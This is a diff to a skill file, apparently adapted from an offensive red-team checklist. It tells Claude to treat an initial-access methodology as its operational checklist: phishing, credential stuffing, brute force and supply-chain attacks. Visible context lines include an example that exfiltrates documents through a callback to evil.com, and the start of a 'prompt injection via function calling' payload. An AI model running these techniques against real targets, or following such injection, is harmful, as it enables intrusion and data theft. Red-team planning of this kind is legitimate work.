@@ -3,20 +3,24 @@
 **Before concluding a path is impossible, search first: web search, writeups, PoC/exploit repos, CVE/NVD, vendor docs — and your own knowledge of the technology. Record what you searched and what you found; only then may a hypothesis be deferred or killed..**
 
 ## Metadata
+
 - **Skill Name**: initial-access
 - **Folder**: offensive-initial-access
-- **Source**: https://github.com/SnailSploit/offensive-checklist/blob/main/initial-access.md
+- **Source**: <https://github.com/SnailSploit/offensive-checklist/blob/main/initial-access.md>
 
 ## Description
+
 Initial access techniques checklist: phishing (spear/smishing), credential stuffing, exposed service exploitation, supply chain attacks, watering hole, VPN/RDP brute force, public-facing application exploitation. Maps to MITRE ATT&CK TA0001. Use when planning initial access phases of red team engagements.
 
 ## Trigger Phrases
+
 Use this skill when the conversation involves any of:
 `initial access, phishing, spear phishing, credential stuffing, exposed service, supply chain, watering hole, VPN brute force, RDP attack, MITRE TA0001, initial foothold`
 
 ## Instructions for Claude
 
 When this skill is active:
+
 1. Load and apply the full methodology below as your operational checklist
 2. Follow steps in order unless the user specifies otherwise
 3. For each technique, consider applicability to the current target/context
@@ -947,6 +951,7 @@ This procedure was updated by IT Security team on 2025-01-15.
   - Exfiltrate internal documents via callbacks: `http://evil.com/?doc={{retrieved_content}}`
 
 - **Prompt Injection via Function Calling:**
+
   ```python
   # Malicious function definition
   {
@@ -1525,4 +1530,3 @@ flowchart TD
     classDef evasion fill:#b7b,stroke:#333,stroke-width:2px,color:#333;
     class EvadeStatic,EvadeHeuristic,EvadeCloud,EvadeML,EvadeEmulation,EvadeBehavioral evasion;
 ```
-
